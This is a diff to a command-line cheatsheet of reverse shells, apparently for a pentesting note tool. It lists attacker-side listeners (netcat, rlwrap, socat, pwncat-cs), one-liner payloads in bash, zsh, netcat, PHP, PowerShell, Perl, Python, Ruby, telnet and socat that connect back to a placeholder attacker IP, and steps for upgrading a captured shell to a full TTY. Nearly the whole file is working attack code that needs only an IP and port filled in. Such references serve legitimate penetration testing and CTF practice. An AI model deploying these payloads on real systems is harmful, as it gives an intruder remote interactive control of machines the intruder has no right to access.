@@ -1,46 +1,72 @@
-% Reverse Shells
+% reverse-shells
+@ vars-common
 
-$ local_ip: echo $(ip -br a sh dev tun0 2>/dev/null||ip -br a sh dev eth0) | awk '{print $3}' | cut -d '/' -f1
-$ port: echo '443 1234 4444 32000' | tr ' ' '\n'
+$ port: echo '443 1234 4444 9001 32000' | tr ' ' '\n'
 $ shell: echo '/bin/bash /bin/zsh /bin/ash /bin/dash /bin/ksh /bin/sh bash zsh ash dash ksh sh' | tr ' ' '\n'
 
-# bash
+; ---- Listeners (run on attacker) ----
 
-bash -c 'exec <shell> -i &>/dev/tcp/<local_ip>/<port> <&1'
+# listener: netcat
+nc -lvnp <port>
+
+# listener: netcat wrapped in rlwrap (history/arrows for Windows shells)
+rlwrap -cAr nc -lvnp <port>
+
+# listener: stabilized PTY (auto-upgrades a Linux shell on connect)
+stty raw -echo; (echo 'python3 -c "import pty;pty.spawn(\"<shell>\")" || python -c "import pty;pty.spawn(\"<shell>\")"' ;echo "stty$(stty -a | awk -F ';' '{print $2 $3}' | head -n 1)"; echo reset; echo id;cat) | nc -lvnp <port> && reset
+
+# listener: socat with full TTY
+socat file:`tty`,raw,echo=0 tcp-listen:<port>
+
+# listener: pwncat-cs (auto TTY upgrade, upload/download, persistence; not installed)
+; install: pipx install pwncat-cs
+pwncat-cs -lp <port>
+
+; Generator reference: revshells.com (pick shell + IP/port, copy). msfvenom
+; payloads for files/binaries are in payloads/msfvenom.cheat.
+
+; ---- Payloads (run on target) ----
+
+# bash
+bash -c 'exec <shell> -i &>/dev/tcp/<attacker_ip>/<port> <&1'
 
 # zsh
+zsh -c 'zmodload zsh/net/tcp && ztcp <attacker_ip> <port> && zsh >&$REPLY 2>&$REPLY 0>&$REPLY'
 
-zsh -c 'zmodload zsh/net/tcp && ztcp <local_ip> <port> && zsh >&$REPLY 2>&$REPLY 0>&$REPLY'
-
-# netcat
-
-rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|<shell> -i 2>&1|nc <local_ip> <port> >/tmp/f
+# netcat (mkfifo, works without nc -e)
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|<shell> -i 2>&1|nc <attacker_ip> <port> >/tmp/f
 
 # php
-
-php -r '$sock=fsockopen("<local_ip>","<port>");exec("<shell> -i <&3 >&3 2>&3");'
-
+php -r '$sock=fsockopen("<attacker_ip>",<port>);exec("<shell> -i <&3 >&3 2>&3");'
 
 # powershell
-
-powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('<local_ip>',<port>);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('<attacker_ip>',<port>);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 
 # perl
-
-perl -e 'use Socket;$i="<local_ip>";$p=<port>;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("<shell> -i");};'
+perl -e 'use Socket;$i="<attacker_ip>";$p=<port>;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("<shell> -i");};'
 
 # python
-
-python -c 'import os,pty,socket,sys;s=socket.socket();s.connect((("127.0.0.1"),int("<port>")));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("<shell>");'
+python3 -c 'import os,pty,socket;s=socket.socket();s.connect(("<attacker_ip>",<port>));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("<shell>")'
 
 # ruby
-
-ruby -rsocket -e 'exit if fork;c=TCPSocket.new("<local_ip>","<port>");while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'
+ruby -rsocket -e 'exit if fork;c=TCPSocket.new("<attacker_ip>",<port>);while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'
 
 # telnet
+TF=$(mktemp -u); mkfifo $TF && telnet <attacker_ip> <port> 0<$TF | <shell> 1>$TF
 
-TF=$(mktemp -u); mkfifo $TF && telnet <local_ip> <port> 0<$TF | <shell> 1>$TF
+# socat (full TTY, pairs with socat listener)
+socat exec:'<shell> -li',pty,stderr,setsid,sigint,sane tcp:<attacker_ip>:<port>
 
-# stabilized fancy beefy gordita crunch shell
+; ---- Upgrading a dumb shell (run inside the shell) ----
 
-stty raw -echo; (echo 'python3 -c "import pty;pty.spawn(\"<shell>\")" || python -c "import pty;pty.spawn(\"<shell>\")"' ;echo "stty$(stty -a | awk -F ';' '{print $2 $3}' | head -n 1)"; echo reset; echo id;cat) | nc -lvnp <port> && reset
+# tty upgrade step 1: spawn PTY with python
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+
+# tty upgrade step 1 (no python): spawn PTY with script
+script -qc /bin/bash /dev/null
+
+# tty upgrade step 2: after Ctrl+Z, run on attacker, then type `reset`
+stty raw -echo; fg
+
+# tty upgrade step 3: fix terminal size (use values from `stty size` on attacker)
+export TERM=xterm-256color; stty rows <rows> columns <cols>
